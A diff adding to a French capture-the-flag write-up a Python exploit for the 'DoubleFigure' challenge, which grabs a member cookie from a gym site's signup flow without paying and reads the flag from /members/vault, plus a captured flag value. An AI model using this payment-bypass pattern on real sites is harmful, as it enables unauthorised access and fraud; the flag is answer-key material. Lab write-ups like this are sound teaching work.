@@ -50,6 +50,48 @@ WEBVERSE{268790358b2cb0989a1576c8675a7e83}
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "DoubleFigure" (Hack The Holiday's 2026, EASY, 75 pts)
+------------------------------------------------------------------------------
+Salle de sport. Le "coffre" reserve aux membres est sur /members/vault. Le flux
+d'inscription (/signup/plan) pose IMMEDIATEMENT un cookie de session "membre"
+-- sans paiement reel ni verification -- et /members/vault FAIT CONFIANCE a ce
+cookie. Il suffit donc de s'inscrire (cookie frais) puis de demander le coffre
+directement pour obtenir le code "member perks" premium = le flag.
+
+Usage : python exploit.py https://<instance>...
+"""
+import sys, re, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+S = requests.Session()
+
+def main():
+    # 1) parcourir le flux d'inscription pour obtenir un cookie de membre "frais"
+    S.get(BASE + "/signup/plan", timeout=20)
+    # on choisit un plan (le serveur pose le cookie membre sans paiement reel)
+    for data in ({"plan": "premium"}, {"plan": "basic"}, {}):
+        S.post(BASE + "/signup/plan", data=data, allow_redirects=True, timeout=20)
+        # 2) demander le coffre directement avec ce cookie frais
+        r = S.get(BASE + "/members/vault", timeout=20)
+        m = re.search(r"WEBVERSE\{[^}]+\}", r.text)
+        print(f"[*] signup {data} -> /members/vault {r.status_code} {'FLAG!' if m else ''}")
+        if m:
+            print("\n[+] FLAG :", m.group(0)); return
+    # fallback : acces direct
+    r = S.get(BASE + "/members/vault", timeout=20)
+    m = re.search(r"WEBVERSE\{[^}]+\}", r.text)
+    print("\n[+] FLAG :", m.group(0) if m else "(voir /members/vault)")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analyse
 
 **Le chemin d'attaque de A à Z.** Le coffre réservé aux membres est sur `/members/vault`, apparemment protégé. Mais le flux d'inscription `/signup/plan` pose immédiatement un cookie de session « membre » sans paiement réel, et le coffre se contente de faire confiance à ce cookie. On s'inscrit donc (cookie frais), puis on demande directement `/members/vault` : le serveur nous sert le contenu premium, dont le code d'avantages membres qui est le flag.
